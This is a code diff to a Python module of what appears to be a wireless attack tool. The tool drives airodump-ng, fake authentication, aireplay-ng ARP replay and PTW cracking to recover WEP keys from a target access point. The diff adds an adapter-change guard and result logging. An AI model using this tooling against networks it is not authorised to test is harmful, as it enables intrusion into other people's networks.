@@ -16,6 +16,7 @@ from rich.table import Table
 
 from adapters.system_tools import terminate_process
 from app.safety import sanitize_filename
+from app.services.attacks.capture_guard import CaptureGuard, report_interruption
 from app.services.attacks.handshake_engine import spawn_process
 from app.services.runtime_helpers import require_selected_network
 from app.ui import BORDER_STYLE, render_playbook_panel
@@ -103,8 +104,21 @@ def run_one_shot(app, command: list[str], *, timeout: float) -> bool:
     return bool(getattr(result, "ok", getattr(result, "returncode", 1) == 0))
 
 
-def collect_ivs(app, interface: str, bssid: str, capture_prefix: Path, *, seconds: float) -> None:
-    """Run ARP replay while airodump writes IVs, showing a bounded live status."""
+def collect_ivs(
+    app,
+    interface: str,
+    bssid: str,
+    capture_prefix: Path,
+    *,
+    seconds: float,
+    guard=None,
+) -> None:
+    """Run ARP replay while airodump writes IVs, showing a bounded live status.
+
+    ``capture_prefix`` is kept for callers that log where the IVs land; the
+    window itself only needs the interface, the target and the deadline.
+    """
+    del capture_prefix  # the CSV/IV file is produced by airodump-ng itself
     replay = None
     try:
         replay = spawn_process(
@@ -120,6 +134,9 @@ def collect_ivs(app, interface: str, bssid: str, capture_prefix: Path, *, second
             while time.monotonic() - started < seconds:
                 elapsed = time.monotonic() - started
                 live.update(_iv_status_table(elapsed, seconds))
+                if guard is not None and guard.lost():
+                    app.console.print("\n[bold red]Adapter changed; stopping IV collection.[/]")
+                    break
                 if replay is not None and replay.poll() is not None:
                     app.console.print("\n[warning]aireplay-ng exited; keeping the capture window open.[/]")
                     replay = None
@@ -239,6 +256,8 @@ def run_wep_attack(app) -> None:
     key: Optional[str] = None
     iv_count = 0
     dump_proc = None
+    guard = CaptureGuard(app)
+    guard.start()
 
     try:
         dump_proc = spawn_process(
@@ -266,13 +285,17 @@ def run_wep_attack(app) -> None:
                 "[warning]Fake authentication did not confirm; ARP replay may fail until the "
                 "AP accepts association.[/]"
             )
-        app.console.print(
-            f"[info]Collecting IVs for {int(WEP_COLLECT_SECONDS)} s with ARP replay...[/]"
-        )
-        collect_ivs(app, interface, bssid, prefix, seconds=WEP_COLLECT_SECONDS)
+        if guard.lost():
+            report_interruption(app, guard)
+        else:
+            app.console.print(
+                f"[info]Collecting IVs for {int(WEP_COLLECT_SECONDS)} s with ARP replay...[/]"
+            )
+            collect_ivs(app, interface, bssid, prefix, seconds=WEP_COLLECT_SECONDS, guard=guard)
     except KeyboardInterrupt:
         app.console.print("\n[bold yellow]WEP capture stopped by user; trying PTW on the capture.[/]")
     finally:
+        guard.stop()
         terminate_process(dump_proc)
         capture_file = locate_capture_file(prefix)
         if capture_file is not None:
@@ -294,5 +317,11 @@ def run_wep_attack(app) -> None:
         app.logger.info(
             "WEP attack completed: %s",
             "key recovered" if key else "no key recovered",
+        )
+        guard.record(
+            "wep_ptw",
+            bssid,
+            "recovered" if key else "failed",
+            f"{iv_count} IVs, capture {capture_file or 'none'}",
         )
         app.current_menu = "attack"
